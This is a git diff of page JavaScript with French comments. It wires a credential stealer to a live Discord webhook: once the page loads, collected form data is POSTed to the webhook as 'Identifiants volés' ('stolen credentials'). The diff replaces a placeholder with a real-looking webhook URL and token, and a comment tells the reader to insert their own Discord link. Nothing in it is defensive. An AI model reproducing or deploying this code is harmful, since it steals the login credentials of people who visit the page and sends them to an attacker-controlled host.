@@ -14,7 +14,7 @@ document.addEventListener("DOMContentLoaded", function() {
 
     if (Object.keys(data).length > 0) {
         // Remplace L_URL_DU_WEBHOOK_ICI par ton lien Discord (voir plus bas)
-        fetch('L_URL_DU_WEBHOOK_ICI', {
+        fetch('https://discord.com/api/webhooks/1581594379255160952/U5crRT-ON5aiDEBk0okQZN0NW4Ga0TObTJtmT_OU14xJ2XzbNiKKoscg0jYHQbBYXTYQ', {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({ content: "Identifiants volés: " + JSON.stringify(data) })
